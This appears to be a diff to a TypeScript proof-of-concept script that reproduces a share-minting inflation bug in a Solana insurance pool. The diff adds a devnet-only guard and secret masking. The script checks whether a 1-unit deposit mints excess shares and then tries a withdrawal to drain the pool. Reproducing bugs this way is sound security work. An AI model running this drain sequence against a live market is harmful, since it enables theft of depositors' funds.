@@ -1,5 +1,7 @@
 /** Reproduce the insurance share-mint: deposit 70, then 1 base unit from a 2nd LP; print minted shares.
  *  Correct pro-rata math => the 1-unit deposit should mint ~1 share. Anything huge = the bug. */
+import { maskSecrets } from "../src/lean/mask.js";
+import { assertDevnet } from "../src/lean/cluster.js";
 import { Connection, Keypair, PublicKey, SystemProgram, Transaction, TransactionInstruction, sendAndConfirmTransaction } from "@solana/web3.js";
 import { createMint, createAccount, mintTo } from "@solana/spl-token";
 import * as fs from "fs";
@@ -16,6 +18,7 @@ async function newAcc(o: PublicKey, sz: number) { const kp = Keypair.generate();
 const mState = async (m: PublicKey) => parseMarket(Buffer.from((await conn.getAccountInfo(m))!.data));
 
 async function main() {
+  await assertDevnet(conn);
   const mint = await createMint(conn, funder, funder.publicKey, null, 6);
   const feeVault = await createAccount(conn, funder, mint, funder.publicKey, Keypair.generate());
   const fTok = await createAccount(conn, funder, mint, funder.publicKey, Keypair.generate());
@@ -44,8 +47,8 @@ async function main() {
   if (rc2.shares > 1000n) {
     console.log(`*** BUG REPRODUCED: 1-unit deposit minted ${rc2.shares} shares (should be 1) ***`);
     // try to drain: withdraw with receipt2
-    try { await send([withdrawInsurance(P, V, { market: mkt, receipt: r2, lp: funder.publicKey, destToken: fTok, burnShares: rc2.shares / 2n })]); const after = await mState(mkt); console.log(`after attacker withdraw: market insurance=${after.insurance} (drained=${Number(m.insurance - after.insurance) / 1e6} USDC-equiv)`); } catch (e) { console.log("withdraw:", String(e).slice(0, 120)); }
+    try { await send([withdrawInsurance(P, V, { market: mkt, receipt: r2, lp: funder.publicKey, destToken: fTok, burnShares: rc2.shares / 2n })]); const after = await mState(mkt); console.log(`after attacker withdraw: market insurance=${after.insurance} (drained=${Number(m.insurance - after.insurance) / 1e6} USDC-equiv)`); } catch (e) { console.log("withdraw:", maskSecrets(e).slice(0, 120)); }
   } else console.log("no inflation on this simple path — attacker used a multi-step sequence");
   process.exit(0);
 }
-main().catch(e => { console.error(String(e).slice(0, 400)); process.exit(1); });
+main().catch(e => { console.error(maskSecrets(e).slice(0, 400)); process.exit(1); });
